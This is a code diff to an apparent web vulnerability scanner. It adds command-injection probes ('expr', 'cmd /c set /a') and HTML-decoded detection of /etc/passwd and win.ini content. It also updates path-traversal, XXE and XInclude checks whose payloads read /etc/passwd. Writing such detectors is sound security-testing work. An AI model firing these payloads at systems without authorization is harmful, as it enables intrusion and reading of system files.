@@ -29,9 +29,11 @@ Checks (each stops at the first confirmed finding for that insertion point):
     reset; the finding warns that the server's state was modified.
   * AngularJS client-side template injection — ``{{a*b}}`` reflected raw inside an ng-app
     page; tentative unless Chromium renders it and shows the product.
-  * OS command injection — output (shell arithmetic), time (sleep / ping), OAST.
+  * OS command injection — output (shell arithmetic, or the whole value run as a command), time
+    (sleep / ping), OAST.
   * Path traversal / file read — classic, absolute, stripped, URL/double-encoded,
-    null-byte and prefix-preserving variants; /etc/passwd or win.ini must appear.
+    null-byte and prefix-preserving variants; /etc/passwd or win.ini must appear (plain or
+    HTML-encoded).
   * XXE (XML bodies) and XInclude (any parameter) — file read or OAST.
   * SSRF / external interaction — OAST URLs in URL-like parameters and headers.
   * Open redirect and CRLF / header injection.
@@ -150,6 +152,16 @@ FORBIDDEN_HEADERS = frozenset({"host", "content-length", "transfer-encoding", "c
                                "keep-alive", "proxy-connection", "te", "trailer", "upgrade", "expect"})
 PASSWD = re.compile(r"root:[^:\n]*:0:0:")
 WININI = re.compile(r"(?i)\[fonts\]|; for 16-bit app support")
+
+
+def _file_hit(text: str, *patterns: re.Pattern) -> Optional[tuple[str, str]]:
+    """(text, match) of a known file's content, also when the page shows it HTML-encoded (root&#x3a;x&#x3a;0)."""
+    for t in (text, html.unescape(text)) if "&" in text else (text,):
+        for p in patterns:
+            m = p.search(t)
+            if m:
+                return t, m.group(0)
+    return None
 
 
 def _rand(n: int = 8) -> str:
@@ -1407,6 +1419,13 @@ async def check_cmdi(c: Ctx, ip: InsertionPoint) -> None:
             if prod in r.text:
                 c.report("cmdi", ip, ip.value + p, f"{a}*{b} = {prod} returned", r, "firm")
                 return
+        # no shell: the value is split into a program and its arguments, so separators do nothing and the
+        # value itself has to be the command
+        for p in (f"expr {a} * {b}", f"cmd /c set /a {a}*{b}"):
+            r = await c.attack(ip, p)
+            if prod in r.text:
+                c.report("cmdi", ip, p, f"the value runs as a command: {a}*{b} = {prod} returned", r, "firm")
+                return
     # (time-based: check_cmdi_time, run later on its own)
     dom = c.oast_new(f"cmdi {ip.label}")
     if dom:
@@ -1415,7 +1434,7 @@ async def check_cmdi(c: Ctx, ip: InsertionPoint) -> None:
 
 
 async def check_traversal(c: Ctx, ip: InsertionPoint) -> None:
-    if PASSWD.search(c.baseline.text) or WININI.search(c.baseline.text):
+    if _file_hit(c.baseline.text, PASSWD, WININI):
         return
     d = "../" * 8
     payloads: list[tuple[str, bool]] = [
@@ -1428,9 +1447,9 @@ async def check_traversal(c: Ctx, ip: InsertionPoint) -> None:
         payloads.append((ip.value.rsplit("/", 1)[0] + "/" + d + "etc/passwd", False))
     for p, raw in payloads:
         r = await c.attack(ip, p, raw=raw)
-        m = PASSWD.search(r.text) or WININI.search(r.text)
-        if m:
-            c.report("path-traversal", ip, p, f"file content returned: {_snippet(r.text, m.group(0), 40)}", r, "firm")
+        hit = _file_hit(r.text, PASSWD, WININI)
+        if hit:
+            c.report("path-traversal", ip, p, f"file content returned: {_snippet(*hit, 40)}", r, "firm")
             return
 
 
@@ -1446,18 +1465,18 @@ async def check_xml(c: Ctx, ip: InsertionPoint) -> None:
             doc = prolog + f'<!DOCTYPE bw [<!ENTITY bwx SYSTEM "{system}">]>' + rest[:m.start(1)] + "&bwx;" + rest[m.end(1):]
             r = await c.attack(ip, doc, raw=True)
             if kind == "file":
-                hit = PASSWD.search(r.text)
+                hit = _file_hit(r.text, PASSWD)
                 if hit:
-                    c.report("xxe", ip, doc[:300], f"external entity read /etc/passwd: {_snippet(r.text, hit.group(0), 40)}", r, "firm")
+                    c.report("xxe", ip, doc[:300], f"external entity read /etc/passwd: {_snippet(*hit, 40)}", r, "firm")
                     return
 
 
 async def check_xinclude(c: Ctx, ip: InsertionPoint) -> None:
     p = '<foo xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/passwd"/></foo>'
     r = await c.attack(ip, p)
-    m = PASSWD.search(r.text)
-    if m and not PASSWD.search(c.baseline.text):
-        c.report("xinclude", ip, p, f"XInclude read /etc/passwd: {_snippet(r.text, m.group(0), 40)}", r, "firm")
+    hit = _file_hit(r.text, PASSWD)
+    if hit and not _file_hit(c.baseline.text, PASSWD):
+        c.report("xinclude", ip, p, f"XInclude read /etc/passwd: {_snippet(*hit, 40)}", r, "firm")
 
 
 async def check_ssrf(c: Ctx, ip: InsertionPoint) -> None:
